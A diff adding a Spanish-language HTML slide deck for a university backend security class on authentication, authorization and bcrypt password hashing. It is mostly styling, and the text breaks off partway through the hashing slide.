@@ -1,0 +1,1236 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DDS · Seguridad Backend · Autenticación y Autorización</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Sora:wght@300;400;600;700;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg:#080d18; --surf:#0f1829; --surf2:#172035; --bd:rgba(255,255,255,.07);
+  --acc:#3b82f6; --acc2:#22d3ee; --acc3:#f59e0b;
+  --green:#10b981; --red:#ef4444; --purple:#a78bfa; --pink:#ec4899;
+  --txt:#e2e8f0; --muted:#64748b;
+  --mono:'JetBrains Mono',monospace; --sans:'Sora',sans-serif;
+  --c-tag:#7ee787; --c-attr:#79c0ff; --c-val:#ffa657;
+  --c-cmt:#8b949e; --c-str:#a5d6ff; --c-kw:#ff7b72;
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{height:100%}
+body{background:var(--bg);color:var(--txt);font-family:var(--sans);overflow:hidden}
+#progress{position:fixed;top:0;left:0;height:3px;background:linear-gradient(90deg,var(--acc),var(--acc2));width:0%;transition:width .4s ease;z-index:100}
+#deck{width:100vw;height:100vh;position:relative;overflow:hidden}
+
+.slide{
+  position:absolute;inset:0;
+  display:flex;flex-direction:column;align-items:center;
+  padding:40px 60px 92px;
+  overflow-y:auto;overflow-x:hidden;
+  opacity:0;transform:translateX(56px);
+  transition:opacity .48s cubic-bezier(.4,0,.2,1),transform .48s cubic-bezier(.4,0,.2,1);
+  pointer-events:none;scroll-behavior:smooth;
+}
+.slide::before,.slide::after{content:'';flex:1 0 0;min-height:0}
+.slide > *{width:100%;max-width:980px;flex-shrink:0}
+.slide.cover > *{max-width:none;width:auto}
+.slide.active{opacity:1;transform:translateX(0);pointer-events:all}
+.slide.out{opacity:0;transform:translateX(-56px)}
+.slide::-webkit-scrollbar{width:8px}
+.slide::-webkit-scrollbar-track{background:transparent}
+.slide::-webkit-scrollbar-thumb{background:rgba(59,130,246,.25);border-radius:4px}
+.slide::-webkit-scrollbar-thumb:hover{background:rgba(59,130,246,.45)}
+.slide{scrollbar-width:thin;scrollbar-color:rgba(59,130,246,.3) transparent}
+
+#deck::after{
+  content:'';position:absolute;left:0;right:0;bottom:0;height:80px;
+  background:linear-gradient(180deg,transparent,var(--bg) 75%);
+  pointer-events:none;z-index:40;
+}
+
+@media (max-height:900px), (max-width:1400px){
+  .slide{padding:28px 44px 84px}
+  .stitle{font-size:clamp(1.3rem,2.4vw,1.9rem);margin-bottom:18px;padding-bottom:10px}
+  .lead{font-size:.82rem;line-height:1.6;margin-bottom:14px}
+  .cover-h1{font-size:clamp(2.2rem,5vw,3.6rem);margin-bottom:16px}
+  .cover-sub{font-size:.95rem;margin-bottom:24px}
+  pre.cb{font-size:.7rem;line-height:1.7;padding:12px 14px}
+  .card{padding:12px 14px}
+  .ct{font-size:.82rem}
+  .cd{font-size:.72rem;line-height:1.5}
+  .ci{font-size:1.3rem;margin-bottom:6px}
+  .two-col{gap:20px}
+  .col-md{width:300px}
+  .grid{gap:11px}
+  .comp-table{font-size:.74rem}
+  .comp-table th{padding:6px 10px}
+  .comp-table td{padding:7px 10px}
+  .agenda-list li{font-size:.86rem;padding:9px 14px}
+  .quote{font-size:.76rem;padding:9px 12px}
+}
+@media (max-height:760px){
+  .slide{padding:22px 38px 80px}
+  .stitle{font-size:1.4rem;margin-bottom:14px}
+  pre.cb{font-size:.66rem;line-height:1.65}
+}
+
+#nav{position:fixed;bottom:28px;left:50%;transform:translateX(-50%);display:flex;align-items:center;gap:16px;background:rgba(15,24,41,.85);backdrop-filter:blur(12px);border:1px solid var(--bd);border-radius:50px;padding:10px 20px;z-index:50}
+#nav button{background:none;border:none;color:var(--txt);font-size:1.1rem;cursor:pointer;padding:4px 10px;border-radius:20px;transition:background .2s}
+#nav button:hover{background:var(--surf2)}
+#snum{font-family:var(--mono);font-size:11px;color:var(--muted);min-width:64px;text-align:center}
+
+/* COVER */
+.cover{background:radial-gradient(ellipse 80% 60% at 50% 40%,rgba(59,130,246,.12) 0%,transparent 70%)}
+.dot-bg{position:absolute;inset:0;background-image:radial-gradient(rgba(59,130,246,.12) 1px,transparent 1px);background-size:34px 34px;pointer-events:none}
+.cover-badge{font-family:var(--mono);font-size:10px;text-transform:uppercase;letter-spacing:3px;color:var(--acc2);margin-bottom:24px}
+.cover-h1{font-size:clamp(2.8rem,6vw,4.6rem);font-weight:800;background:linear-gradient(135deg,#e2e8f0,#93c5fd,var(--acc2));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;line-height:1.05;margin-bottom:20px}
+.cover-sub{font-size:1.05rem;color:var(--muted);margin-bottom:32px;max-width:680px;line-height:1.6}
+.cover-meta{font-family:var(--mono);font-size:10px;color:#334155;text-transform:uppercase;letter-spacing:2px}
+.cover-pills{display:flex;gap:10px;flex-wrap:wrap;margin-bottom:32px;justify-content:center}
+
+/* TYPOGRAPHY */
+.eyebrow{font-family:var(--mono);font-size:10px;text-transform:uppercase;letter-spacing:3px;color:var(--acc);margin-bottom:14px}
+.stitle{font-size:clamp(1.5rem,2.8vw,2.3rem);font-weight:800;margin-bottom:24px;position:relative;padding-bottom:14px}
+.stitle::after{content:'';position:absolute;bottom:0;left:0;width:44px;height:3px;background:linear-gradient(90deg,var(--acc),var(--acc2))}
+.lead{font-size:.9rem;color:var(--muted);line-height:1.7;margin-bottom:18px}
+
+/* PILLS */
+.pill{display:inline-block;font-family:var(--mono);font-size:10px;font-weight:700;padding:4px 10px;border-radius:20px;text-transform:uppercase;letter-spacing:.5px}
+.pb{background:rgba(59,130,246,.15);color:#93c5fd;border:1px solid rgba(59,130,246,.3)}
+.pc{background:rgba(34,211,238,.15);color:#67e8f9;border:1px solid rgba(34,211,238,.3)}
+.pa{background:rgba(245,158,11,.15);color:#fcd34d;border:1px solid rgba(245,158,11,.3)}
+.pg{background:rgba(16,185,129,.15);color:#6ee7b7;border:1px solid rgba(16,185,129,.3)}
+.pr{background:rgba(239,68,68,.15);color:#fca5a5;border:1px solid rgba(239,68,68,.3)}
+.pp{background:rgba(167,139,250,.15);color:#c4b5fd;border:1px solid rgba(167,139,250,.3)}
+
+/* CARDS */
+.grid{display:grid;gap:14px;width:100%}
+.g2{grid-template-columns:repeat(2,1fr)}
+.g3{grid-template-columns:repeat(3,1fr)}
+.g4{grid-template-columns:repeat(4,1fr)}
+.card{background:var(--surf);border:1px solid var(--bd);border-radius:12px;padding:16px 18px;transition:border-color .2s,transform .2s}
+.card:hover{border-color:rgba(59,130,246,.3);transform:translateY(-2px)}
+.ci{font-size:1.5rem;margin-bottom:8px}
+.ct{font-size:.9rem;font-weight:700;margin-bottom:5px;color:var(--txt)}
+.cd{font-size:.78rem;color:var(--muted);line-height:1.55}
+
+/* CODE */
+.code-file{font-family:var(--mono);font-size:.68rem;color:var(--muted);background:var(--surf2);border:1px solid var(--bd);border-bottom:none;padding:6px 14px;border-radius:8px 8px 0 0;display:inline-block}
+pre.cb{background:#0d1117;border:1px solid var(--bd);border-radius:0 8px 8px 8px;padding:16px 18px;font-family:var(--mono);font-size:.76rem;line-height:1.85;color:#c9d1d9;overflow:auto;tab-size:2;width:100%}
+pre.cb .k{color:var(--c-kw)} pre.cb .s{color:var(--c-str)} pre.cb .c{color:var(--c-cmt)}
+pre.cb .t{color:var(--c-tag)} pre.cb .a{color:var(--c-attr)} pre.cb .v{color:var(--c-val)}
+pre.cb .fn{color:#d2a8ff} pre.cb .hl{background:rgba(59,130,246,.12);display:block;margin:0 -18px;padding:0 18px;border-left:2px solid var(--acc)}
+pre.cb .bad{background:rgba(239,68,68,.12);display:block;margin:0 -18px;padding:0 18px;border-left:2px solid var(--red)}
+pre.cb .good{background:rgba(16,185,129,.12);display:block;margin:0 -18px;padding:0 18px;border-left:2px solid var(--green)}
+
+/* LAYOUT */
+.two-col{display:flex;gap:28px;width:100%;align-items:flex-start}
+.col{flex:1;min-width:0} .col-sm{width:260px;flex-shrink:0} .col-md{width:340px;flex-shrink:0}
+
+/* AGENDA */
+.agenda-list{list-style:none;display:flex;flex-direction:column;gap:10px}
+.agenda-list li{display:flex;align-items:center;gap:14px;font-size:.95rem;color:var(--txt);padding:11px 16px;background:var(--surf);border:1px solid var(--bd);border-radius:10px}
+.anum{font-family:var(--mono);font-size:.72rem;color:var(--acc);font-weight:700;min-width:24px}
+
+/* QUOTE */
+.quote{border-left:3px solid var(--acc2);padding:10px 14px;background:rgba(34,211,238,.05);border-radius:0 8px 8px 0;font-size:.84rem;color:var(--muted);line-height:1.6;margin-top:14px}
+.quote.bad{border-left-color:var(--red);background:rgba(239,68,68,.06);color:#fca5a5}
+.quote.good{border-left-color:var(--green);background:rgba(16,185,129,.06);color:#6ee7b7}
+
+/* COMP TABLE */
+.comp-table{width:100%;border-collapse:collapse;font-size:.82rem}
+.comp-table th{font-family:var(--mono);font-size:.68rem;text-transform:uppercase;letter-spacing:1px;color:var(--muted);padding:8px 14px;border-bottom:1px solid var(--bd);text-align:left}
+.comp-table td{padding:10px 14px;border-bottom:1px solid rgba(255,255,255,.04);vertical-align:top;line-height:1.5}
+.comp-table tr:hover td{background:rgba(255,255,255,.02)}
+
+/* AUTH vs AUTHZ SPLIT */
+.split-cmp{display:grid;grid-template-columns:1fr auto 1fr;gap:0;align-items:stretch;width:100%;margin:14px 0}
+.split-side{padding:22px 24px;border-radius:14px}
+.split-side.authn{background:linear-gradient(135deg,rgba(59,130,246,.12),rgba(34,211,238,.06));border:1px solid rgba(59,130,246,.3)}
+.split-side.authz{background:linear-gradient(135deg,rgba(167,139,250,.12),rgba(236,72,153,.06));border:1px solid rgba(167,139,250,.3)}
+.split-mid{display:flex;align-items:center;justify-content:center;padding:0 16px;font-family:var(--mono);font-size:.7rem;color:var(--muted);font-weight:700}
+.split-h{font-family:var(--mono);font-size:.7rem;text-transform:uppercase;letter-spacing:2px;color:var(--muted);margin-bottom:6px}
+.split-title{font-size:1.4rem;font-weight:800;margin-bottom:12px}
+.split-title.authn{color:#93c5fd}
+.split-title.authz{color:#c4b5fd}
+.split-q{font-size:1rem;font-style:italic;margin-bottom:10px;color:var(--txt)}
+.split-list{list-style:none;font-size:.82rem;color:var(--muted);line-height:1.8}
+.split-list li::before{content:'→ ';color:var(--acc2);font-weight:700}
+
+/* JWT ANATOMY ANIMATION */
+.jwt-anatomy{font-family:var(--mono);font-size:1.05rem;font-weight:700;text-align:center;background:#0d1117;border:1px solid var(--bd);border-radius:12px;padding:22px 16px;line-height:1.8;word-break:break-all;letter-spacing:.5px;margin-bottom:20px;cursor:pointer;position:relative;overflow:hidden}
+.jwt-part{padding:4px 6px;border-radius:4px;transition:all .3s ease;display:inline}
+.jwt-part.header{background:rgba(239,68,68,.18);color:#fca5a5;border-bottom:2px solid var(--red)}
+.jwt-part.payload{background:rgba(167,139,250,.18);color:#c4b5fd;border-bottom:2px solid var(--purple)}
+.jwt-part.sig{background:rgba(34,211,238,.18);color:#67e8f9;border-bottom:2px solid var(--acc2)}
+.jwt-dot{color:var(--muted);margin:0 2px}
+.jwt-legend{display:grid;grid-template-columns:repeat(3,1fr);gap:14px;margin-top:8px}
+.jwt-leg-card{padding:14px 16px;border-radius:10px;background:var(--surf);border:1px solid var(--bd);position:relative;overflow:hidden}
+.jwt-leg-card::before{content:'';position:absolute;top:0;left:0;right:0;height:3px}
+.jwt-leg-card.header::before{background:var(--red)}
+.jwt-leg-card.payload::before{background:var(--purple)}
+.jwt-leg-card.sig::before{background:var(--acc2)}
+.jwt-leg-card h4{font-family:var(--mono);font-size:.78rem;text-transform:uppercase;letter-spacing:1.5px;margin-bottom:6px}
+.jwt-leg-card.header h4{color:#fca5a5}
+.jwt-leg-card.payload h4{color:#c4b5fd}
+.jwt-leg-card.sig h4{color:#67e8f9}
+.jwt-leg-card p{font-size:.74rem;color:var(--muted);line-height:1.55}
+.jwt-decode{font-family:var(--mono);font-size:.7rem;background:#0d1117;border:1px solid var(--bd);border-radius:6px;padding:8px 10px;margin-top:8px;color:#a5d6ff;white-space:pre-wrap}
+
+/* JWT LIFECYCLE FLOW */
+.flow{display:grid;grid-template-columns:1fr 80px 1fr;gap:0;width:100%;margin:14px 0;align-items:stretch}
+.flow-actor{background:var(--surf);border:1px solid var(--bd);border-radius:12px;padding:18px 20px;display:flex;flex-direction:column;align-items:center;gap:8px}
+.flow-actor .ic{font-size:2.2rem}
+.flow-actor h4{font-size:.95rem;font-weight:700}
+.flow-actor p{font-size:.72rem;color:var(--muted);text-align:center}
+.flow-steps{display:flex;flex-direction:column;gap:8px;justify-content:center}
+.flow-step{font-family:var(--mono);font-size:.62rem;color:var(--muted);padding:5px 8px;background:var(--surf);border:1px solid var(--bd);border-radius:6px;text-align:center;position:relative;animation:pulseFlow 2.4s ease-in-out infinite}
+.flow-step.req{color:#93c5fd;border-color:rgba(59,130,246,.3)}
+.flow-step.res{color:#6ee7b7;border-color:rgba(16,185,129,.3)}
+.flow-step::after{content:'';position:absolute;right:-6px;top:50%;width:0;height:0;border-left:6px solid currentColor;border-top:4px solid transparent;border-bottom:4px solid transparent;transform:translateY(-50%);opacity:.6}
+.flow-step.res::after{content:'';right:auto;left:-6px;border-left:none;border-right:6px solid currentColor}
+@keyframes pulseFlow{0%,100%{opacity:.7}50%{opacity:1;box-shadow:0 0 12px rgba(59,130,246,.25)}}
+
+/* TIMELINE STEPS */
+.tl{display:flex;flex-direction:column;gap:10px;width:100%;position:relative;padding-left:32px}
+.tl::before{content:'';position:absolute;left:14px;top:8px;bottom:8px;width:2px;background:linear-gradient(180deg,var(--acc),var(--acc2),var(--purple));border-radius:2px}
+.tl-step{position:relative;background:var(--surf);border:1px solid var(--bd);border-radius:10px;padding:12px 16px}
+.tl-step::before{content:attr(data-n);position:absolute;left:-28px;top:50%;transform:translateY(-50%);width:28px;height:28px;background:var(--acc);color:#fff;border-radius:50%;display:flex;align-items:center;justify-content:center;font-family:var(--mono);font-size:.74rem;font-weight:700;border:3px solid var(--bg)}
+.tl-step h4{font-size:.88rem;font-weight:700;margin-bottom:3px}
+.tl-step p{font-size:.76rem;color:var(--muted);line-height:1.5}
+.tl-step code{font-family:var(--mono);font-size:.72rem;color:var(--c-str)}
+
+/* HASH ANIMATION */
+.hash-demo{display:grid;grid-template-columns:1fr auto 1fr;gap:18px;align-items:center;margin:18px 0;padding:18px;background:var(--surf);border:1px solid var(--bd);border-radius:12px}
+.hash-box{padding:14px;background:#0d1117;border-radius:8px;font-family:var(--mono);text-align:center;border:1px solid var(--bd)}
+.hash-box.input{color:#fca5a5;border-color:rgba(239,68,68,.3)}
+.hash-box.output{color:#6ee7b7;border-color:rgba(16,185,129,.3);font-size:.72rem;word-break:break-all}
+.hash-box .lbl{font-size:.6rem;text-transform:uppercase;letter-spacing:1.5px;color:var(--muted);margin-bottom:8px;display:block}
+.hash-arrow{font-size:1.8rem;color:var(--acc2);animation:hashPulse 1.8s ease-in-out infinite}
+@keyframes hashPulse{0%,100%{transform:scale(1)}50%{transform:scale(1.15)}}
+
+/* ERROR ALERTS */
+.err-alert{border-left:4px solid var(--red);background:linear-gradient(90deg,rgba(239,68,68,.1),rgba(239,68,68,.02));padding:14px 18px;border-radius:0 10px 10px 0;margin-bottom:12px}
+.err-alert .et{font-weight:700;color:#fca5a5;font-size:.95rem;margin-bottom:5px;display:flex;align-items:center;gap:8px}
+.err-alert .ed{font-size:.78rem;color:var(--muted);line-height:1.6}
+.err-alert .ec{font-family:var(--mono);background:#0d1117;padding:6px 10px;border-radius:6px;font-size:.72rem;color:#fca5a5;display:inline-block;margin-top:6px}
+
+.ok-alert{border-left:4px solid var(--green);background:linear-gradient(90deg,rgba(16,185,129,.1),rgba(16,185,129,.02));padding:14px 18px;border-radius:0 10px 10px 0;margin-bottom:12px}
+.ok-alert .et{font-weight:700;color:#6ee7b7;font-size:.95rem;margin-bottom:5px;display:flex;align-items:center;gap:8px}
+.ok-alert .ed{font-size:.78rem;color:var(--muted);line-height:1.6}
+
+/* COMPARISON DUAL */
+.dual{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin:10px 0}
+.dual > div{padding:14px 16px;border-radius:10px}
+.dual .wrong{background:rgba(239,68,68,.08);border:1px solid rgba(239,68,68,.25)}
+.dual .right{background:rgba(16,185,129,.08);border:1px solid rgba(16,185,129,.25)}
+.dual h5{font-family:var(--mono);font-size:.7rem;text-transform:uppercase;letter-spacing:1.5px;margin-bottom:8px}
+.dual .wrong h5{color:#fca5a5}
+.dual .right h5{color:#6ee7b7}
+
+/* PADLOCK ANIMATION */
+.padlock-wrap{display:flex;justify-content:center;margin:18px 0;perspective:600px}
+.padlock{width:120px;height:140px;position:relative;animation:lockFloat 3.5s ease-in-out infinite}
+.padlock-body{position:absolute;bottom:0;width:120px;height:90px;background:linear-gradient(135deg,var(--acc),var(--acc2));border-radius:14px;box-shadow:0 12px 32px rgba(59,130,246,.4)}
+.padlock-shackle{position:absolute;top:0;left:25px;width:70px;height:70px;border:8px solid var(--acc2);border-bottom:none;border-radius:35px 35px 0 0;box-sizing:border-box}
+.padlock-key{position:absolute;left:50%;top:55%;transform:translate(-50%,-50%);width:14px;height:22px;background:#fff;border-radius:4px}
+.padlock-key::after{content:'';position:absolute;left:50%;top:100%;transform:translateX(-50%);width:4px;height:14px;background:#fff}
+@keyframes lockFloat{0%,100%{transform:translateY(0) rotateY(0)}50%{transform:translateY(-8px) rotateY(15deg)}}
+
+/* RBAC TABLE */
+.rbac-grid{display:grid;grid-template-columns:120px repeat(4,1fr);gap:0;border:1px solid var(--bd);border-radius:10px;overflow:hidden;font-size:.78rem;width:100%}
+.rbac-grid > div{padding:10px 12px;border-bottom:1px solid var(--bd);border-right:1px solid var(--bd)}
+.rbac-grid > div:last-child{border-right:none}
+.rbac-h{background:var(--surf2);font-family:var(--mono);font-size:.7rem;text-transform:uppercase;letter-spacing:1px;color:var(--muted);font-weight:700}
+.rbac-rol{font-weight:700;background:var(--surf)}
+.rbac-y{color:#6ee7b7;text-align:center;font-weight:700}
+.rbac-n{color:#fca5a5;text-align:center;font-weight:700}
+
+/* XSS DEMO */
+.xss-demo{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin:14px 0}
+.xss-box{padding:16px;border-radius:12px;position:relative;overflow:hidden}
+.xss-box.bad{background:linear-gradient(135deg,rgba(239,68,68,.1),rgba(239,68,68,.02));border:1px solid rgba(239,68,68,.3)}
+.xss-box.good{background:linear-gradient(135deg,rgba(16,185,129,.1),rgba(16,185,129,.02));border:1px solid rgba(16,185,129,.3)}
+.xss-box h4{font-size:.88rem;margin-bottom:8px;display:flex;align-items:center;gap:6px}
+.xss-box.bad h4{color:#fca5a5}
+.xss-box.good h4{color:#6ee7b7}
+.xss-code{font-family:var(--mono);font-size:.7rem;background:#0d1117;padding:8px 10px;border-radius:6px;color:#c9d1d9;margin:6px 0;line-height:1.6}
+.xss-arrow{font-family:var(--mono);font-size:.7rem;color:var(--muted);text-align:center;padding:3px 0}
+
+/* STATUS CODES */
+.status-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:12px;width:100%}
+.status-card{background:var(--surf);border:1px solid var(--bd);border-radius:12px;padding:18px 20px;text-align:center;position:relative;overflow:hidden}
+.status-card .num{font-family:var(--mono);font-size:2.4rem;font-weight:800;line-height:1;margin-bottom:6px}
+.status-card .lbl{font-size:.9rem;font-weight:700;margin-bottom:8px}
+.status-card .desc{font-size:.74rem;color:var(--muted);line-height:1.5}
+.status-card.s401 .num{color:#fcd34d} .status-card.s401{border-color:rgba(245,158,11,.3)}
+.status-card.s403 .num{color:#fca5a5} .status-card.s403{border-color:rgba(239,68,68,.3)}
+.status-card.s500 .num{color:#c4b5fd} .status-card.s500{border-color:rgba(167,139,250,.3)}
+
+/* ANIMATIONS */
+@keyframes fadeUp{from{opacity:0;transform:translateY(18px)}to{opacity:1;transform:translateY(0)}}
+@keyframes fadeIn{from{opacity:0}to{opacity:1}}
+@keyframes slideInLeft{from{opacity:0;transform:translateX(-30px)}to{opacity:1;transform:translateX(0)}}
+@keyframes slideInRight{from{opacity:0;transform:translateX(30px)}to{opacity:1;transform:translateX(0)}}
+@keyframes zoomIn{from{opacity:0;transform:scale(.85)}to{opacity:1;transform:scale(1)}}
+
+.slide.active .eyebrow{animation:fadeUp .30s ease both}
+.slide.active .stitle{animation:fadeUp .36s ease both .06s}
+.slide.active .card{animation:fadeUp .38s ease both}
+.slide.active .card:nth-child(2){animation-delay:.09s}
+.slide.active .card:nth-child(3){animation-delay:.17s}
+.slide.active .card:nth-child(4){animation-delay:.25s}
+.slide.active pre.cb{animation:fadeIn .5s ease both .1s}
+.slide.active .ani-1{animation:fadeUp .38s ease both .05s}
+.slide.active .ani-2{animation:fadeUp .38s ease both .14s}
+.slide.active .ani-3{animation:fadeUp .38s ease both .23s}
+.slide.active .ani-4{animation:fadeUp .38s ease both .32s}
+.slide.active .tl-step{animation:slideInLeft .42s ease both}
+.slide.active .tl-step:nth-child(2){animation-delay:.08s}
+.slide.active .tl-step:nth-child(3){animation-delay:.16s}
+.slide.active .tl-step:nth-child(4){animation-delay:.24s}
+.slide.active .tl-step:nth-child(5){animation-delay:.32s}
+.slide.active .tl-step:nth-child(6){animation-delay:.4s}
+.slide.active .tl-step:nth-child(7){animation-delay:.48s}
+.slide.active .err-alert{animation:slideInLeft .4s ease both}
+.slide.active .err-alert:nth-child(2){animation-delay:.1s}
+.slide.active .err-alert:nth-child(3){animation-delay:.2s}
+.slide.active .err-alert:nth-child(4){animation-delay:.3s}
+.slide.active .err-alert:nth-child(5){animation-delay:.4s}
+.slide.active .jwt-anatomy{animation:zoomIn .55s ease both}
+.slide.active .jwt-leg-card{animation:fadeUp .4s ease both .2s}
+.slide.active .jwt-leg-card:nth-child(2){animation-delay:.32s}
+.slide.active .jwt-leg-card:nth-child(3){animation-delay:.44s}
+.slide.active .split-side.authn{animation:slideInLeft .5s ease both}
+.slide.active .split-side.authz{animation:slideInRight .5s ease both .15s}
+.slide.active .status-card{animation:zoomIn .42s ease both}
+.slide.active .status-card:nth-child(2){animation-delay:.12s}
+.slide.active .status-card:nth-child(3){animation-delay:.24s}
+
+/* HOVER REVEAL JWT */
+.jwt-anatomy:hover .jwt-part{opacity:.35}
+.jwt-anatomy:hover .jwt-part:hover{opacity:1;transform:scale(1.08)}
+</style>
+</head>
+<body>
+<div id="progress"></div>
+<div id="deck">
+
+<!-- ═══ SLIDE 0 — PORTADA ═══ -->
+<div class="slide cover" data-i="0">
+  <div class="dot-bg"></div>
+  <div class="cover-badge">DDS · Unidad 18 · Seguridad Backend</div>
+  <h1 class="cover-h1">Autenticación &<br>Autorización</h1>
+  <p class="cover-sub">JWT · bcrypt · Middlewares de seguridad · Refresh Tokens · OAuth · Errores frecuentes que NO debés cometer</p>
+  <div class="padlock-wrap" style="margin:0 0 24px">
+    <div class="padlock">
+      <div class="padlock-shackle"></div>
+      <div class="padlock-body"><div class="padlock-key"></div></div>
+    </div>
+  </div>
+  <div class="cover-pills">
+    <span class="pill pb">Authentication</span>
+    <span class="pill pc">Authorization</span>
+    <span class="pill pg">JWT</span>
+    <span class="pill pa">bcrypt</span>
+    <span class="pill pp">RBAC</span>
+    <span class="pill pr">OAuth 2.0</span>
+  </div>
+  <div class="cover-meta">UTN FRC · Desarrollo de Software · 2026</div>
+</div>
+
+<!-- ═══ SLIDE 1 — AGENDA ═══ -->
+<div class="slide" data-i="1">
+  <div class="eyebrow">00 · Agenda</div>
+  <h2 class="stitle">¿Qué vemos hoy? · 1:30 hs</h2>
+  <ul class="agenda-list" style="max-width:680px">
+    <li><span class="anum">01</span> Autenticación vs Autorización — la diferencia que TODOS confunden</li>
+    <li><span class="anum">02</span> Hasheo seguro de contraseñas: bcrypt, salt y cost factor</li>
+    <li><span class="anum">03</span> JWT: anatomía, firma y ciclo de vida</li>
+    <li><span class="anum">04</span> Implementación en Express: registro, login y middlewares</li>
+    <li><span class="anum">05</span> Refresh tokens · Cookies httpOnly vs localStorage</li>
+    <li><span class="anum">06</span> OAuth 2.0 y delegación de identidad</li>
+    <li><span class="anum">07</span> 🚨 Top 10 errores que cometen los alumnos</li>
+    <li><span class="anum">08</span> Aspectos críticos y buenas prácticas</li>
+  </ul>
+  <div class="quote" style="max-width:680px">⏱️ <strong>Plan de tiempos:</strong> Conceptos 25 min · JWT y código 35 min · Refresh/OAuth 15 min · Errores frecuentes 15 min</div>
+</div>
+
+<!-- ═══ SLIDE 2 — AUTHN vs AUTHZ ═══ -->
+<div class="slide" data-i="2">
+  <div class="eyebrow">01 · Conceptos</div>
+  <h2 class="stitle">Autenticación vs Autorización</h2>
+  <p class="lead">El error N° 1 de la cursada: usar estos términos como sinónimos. <strong style="color:var(--acc2)">No lo son.</strong> Son dos procesos distintos que ocurren en momentos distintos.</p>
+
+  <div class="split-cmp">
+    <div class="split-side authn">
+      <div class="split-h">Paso 1</div>
+      <div class="split-title authn">🔐 Autenticación</div>
+      <div class="split-q">"¿Quién sos?"</div>
+      <p style="font-size:.82rem;color:var(--muted);line-height:1.6;margin-bottom:12px">Verifica la <strong>identidad</strong> del usuario. Confirma que es quien dice ser.</p>
+      <ul class="split-list">
+        <li>Algo que SABÉS — contraseña, PIN</li>
+        <li>Algo que TENÉS — celular, token físico</li>
+        <li>Algo que SOS — huella, cara, voz</li>
+      </ul>
+    </div>
+    <div class="split-mid">→</div>
+    <div class="split-side authz">
+      <div class="split-h">Paso 2</div>
+      <div class="split-title authz">🛡️ Autorización</div>
+      <div class="split-q">"¿Qué podés hacer?"</div>
+      <p style="font-size:.82rem;color:var(--muted);line-height:1.6;margin-bottom:12px">Determina <strong>qué recursos</strong> puede acceder el usuario YA autenticado.</p>
+      <ul class="split-list">
+        <li>Roles — admin, vendedor, usuario</li>
+        <li>Permisos — read, write, delete</li>
+        <li>Reglas de negocio</li>
+      </ul>
+    </div>
+  </div>
+
+  <div class="quote good">✅ <strong>Ejemplo concreto:</strong> Vos entrás al edificio con tu DNI (autenticación). Pero el portero no te deja entrar a la oficina del gerente porque no tenés el rol (autorización). Que hayas iniciado sesión NO significa que puedas hacer todo.</div>
+</div>
+
+<!-- ═══ SLIDE 3 — MÉTODOS DE AUTENTICACIÓN ═══ -->
+<div class="slide" data-i="3">
+  <div class="eyebrow">01 · Conceptos</div>
+  <h2 class="stitle">Métodos de autenticación en la web</h2>
+  <div class="grid g3">
+    <div class="card ani-1">
+      <div class="ci">🔑</div>
+      <div class="ct">Usuario + contraseña</div>
+      <div class="cd">El clásico. Credenciales en BD <strong style="color:var(--red)">hasheadas</strong>, nunca en texto plano. Es lo que vamos a implementar hoy.</div>
+    </div>
+    <div class="card ani-1">
+      <div class="ci">📱</div>
+      <div class="ct">MFA — Multifactor</div>
+      <div class="cd">Combina dos o más factores: contraseña + OTP por SMS o app (Google Authenticator, Authy).</div>
+    </div>
+    <div class="card ani-2">
+      <div class="ci">✉️</div>
+      <div class="ct">Passwordless</div>
+      <div class="cd">Enlace mágico al mail (magic link). Sin contraseñas que recordar ni perder.</div>
+    </div>
+    <div class="card ani-2">
+      <div class="ci">🌐</div>
+      <div class="ct">OAuth · Social Login</div>
+      <div class="cd">"Iniciar sesión con Google/GitHub". La app DELEGA la autenticación al proveedor. Lo vemos al final.</div>
+    </div>
+    <div class="card ani-3">
+      <div class="ci">👆</div>
+      <div class="ct">Biometría</div>
+      <div class="cd">Huella, cara, voz. Cada vez más común en mobile. Combina con otros factores.</div>
+    </div>
+    <div class="card ani-3">
+      <div class="ci">🔐</div>
+      <div class="ct">Passkeys (WebAuthn)</div>
+      <div class="cd">Estándar FIDO2 con criptografía de clave pública. <strong>Es el FUTURO</strong> de la auth web. Google/Apple/Microsoft ya lo soportan.</div>
+    </div>
+  </div>
+  <div class="quote">💡 Para el TP usamos usuario + contraseña + JWT — pero tenés que CONOCER las alternativas. El examen pregunta por estas.</div>
+</div>
+
+<!-- ═══ SLIDE 4 — HASHING ═══ -->
+<div class="slide" data-i="4">
+  <div class="eyebrow">02 · Contraseñas</div>
+  <h2 class="stitle">Hasheo de contraseñas: la regla de oro</h2>
+
+  <div class="hash-demo ani-1">
+    <div class="hash-box input">
+      <span class="lbl">Entrada</span>
+      <div style="font-size:1rem">"miPassword123"</div>
+    </div>
+    <div class="hash-arrow">→ bcrypt →</div>
+    <div class="hash-box output">
+      <span class="lbl">Hash almacenado</span>
+      <div>$2b$12$N9qo8uLOickgx2ZMRZoMyeIjZAgcfl7p92ldGxad68LJZdL17lhWy</div>
+    </div>
+  </div>
+
+  <div class="two-col">
+    <div class="col">
+      <div class="err-alert">
+        <div class="et">🚫 JAMÁS hagas esto</div>
+        <div class="ed">Guardar la contraseña en <strong>texto plano</strong> en la BD. Si se filtra la base, se filtran TODAS las cuentas de tus usuarios, en cualquier otro sitio donde la reutilicen.</div>
+        <span class="ec">password: "miPassword123"  // ❌</span>
+      </div>
+      <div class="err-alert">
+        <div class="et">⚠️ Tampoco esto</div>
+        <div class="ed">Usar <strong>MD5, SHA-1 o SHA-256 sin salt</strong>. Son rápidos a propósito — eso los hace inseguros. Una GPU rompe SHA-256 sin salt a miles de millones de hashes por segundo.</div>
+        <span class="ec">crypto.createHash('md5')  // ❌</span>
+      </div>
+    </div>
+    <div class="col">
+      <div class="ok-alert">
+        <div class="et">✅ bcrypt — estándar mínimo</div>
+        <div class="ed">Salt automático + cost factor configurable. Hace el hash <strong>deliberadamente lento</strong> para resistir fuerza bruta. Cost 12 ≈ 250ms por hash.</div>
+      </div>
+      <div class="ok-alert">
